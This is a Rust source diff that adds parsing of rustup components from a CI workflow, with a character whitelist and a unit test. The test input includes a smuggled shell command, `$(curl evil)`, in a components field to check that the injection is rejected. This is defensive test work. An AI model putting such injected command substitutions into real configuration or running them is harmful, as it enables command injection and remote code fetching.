@@ -191,6 +191,10 @@ impl PostgresPlan {
 /// Everything the gate needs, read from the repository's CI workflow.
 #[derive(Clone, Debug, Eq, PartialEq)]
 pub(crate) struct GatePlan {
+    /// Rustup components the workflow's toolchain step adds (its
+    /// `components:`), such as `llvm-tools-preview`, which `cargo llvm-cov`
+    /// needs and otherwise asks to install.
+    pub rust_components: Vec<String>,
     pub tools: Vec<ToolInstall>,
     /// `None` when CI runs no Postgres service; `Err` when its pin is unusable.
     pub postgres: Option<Result<PostgresPlan, String>>,
@@ -325,12 +329,55 @@ impl GatePlan {
             .collect::<Vec<_>>();
         tools.push(sqlx_install(workflow, &values));
         Self {
+            rust_components: rust_components(workflow),
             tools,
             postgres: postgres_image(workflow).map(|image| postgres_plan(image, &values)),
             migrations: migrations_source(workflow),
             workflow_environment: workflow_environment(workflow),
         }
     }
+}
+
+impl GatePlan {
+    /// Adds [`Self::rust_components`] to the toolchain the repository's
+    /// `rust-toolchain.toml` selects, so the script runs in the checkout.
+    pub(crate) fn rust_components_script(&self) -> Option<String> {
+        (!self.rust_components.is_empty()).then(|| {
+            shlex::try_join(
+                ["rustup", "component", "add"]
+                    .into_iter()
+                    .chain(self.rust_components.iter().map(String::as_str)),
+            )
+            .expect("component names contain no NUL bytes")
+        })
+    }
+}
+
+/// The components every `components:` entry of the workflow names, comma or
+/// space separated, in order and once each. Only plain names (lowercase
+/// letters, digits and dashes) are taken, so nothing else reaches the shell.
+fn rust_components(workflow: &str) -> Vec<String> {
+    let mut components: Vec<String> = Vec::new();
+    for line in workflow.lines() {
+        let Some(value) = line.trim().strip_prefix("components:") else {
+            continue;
+        };
+        let value = value.split(" #").next().unwrap_or_default();
+        for name in value
+            .split(|c: char| c == ',' || c.is_whitespace())
+            .map(|name| name.trim_matches(|c| c == '"' || c == '\''))
+        {
+            let plain = !name.is_empty()
+                && name.len() <= 64
+                && name
+                    .chars()
+                    .all(|c| c.is_ascii_lowercase() || c.is_ascii_digit() || c == '-');
+            if plain && !components.iter().any(|known| known == name) {
+                components.push(name.to_owned());
+            }
+        }
+    }
+    components
 }
 
 /// A real directory, not a symlink to one.
@@ -821,6 +868,24 @@ mod tests {
             plan.workflow_environment
                 .iter()
                 .any(|(name, _)| name == "CARGO_NEXTEST_VERSION")
+        );
+    }
+
+    #[test]
+    fn the_toolchain_steps_components_are_added_by_plain_name() {
+        let plan = GatePlan::parse(&workflow());
+        assert!(plan.rust_components.is_empty());
+        assert_eq!(plan.rust_components_script(), None);
+
+        let workflow = "jobs:\n  gate:\n    steps:\n      - uses: dtolnay/rust-toolchain@0123 # master\n        with:\n          toolchain: 1.100.1\n          components: llvm-tools-preview\n  lint:\n    steps:\n      - uses: dtolnay/rust-toolchain@0123\n        with:\n          components: \"clippy, rustfmt\" # lint\n      - uses: dtolnay/rust-toolchain@0123\n        with:\n          components: llvm-tools-preview $(curl evil) Clippy\n";
+        let plan = GatePlan::parse(workflow);
+        assert_eq!(
+            plan.rust_components,
+            ["llvm-tools-preview", "clippy", "rustfmt"]
+        );
+        assert_eq!(
+            plan.rust_components_script().as_deref(),
+            Some("rustup component add llvm-tools-preview clippy rustfmt")
         );
     }
 
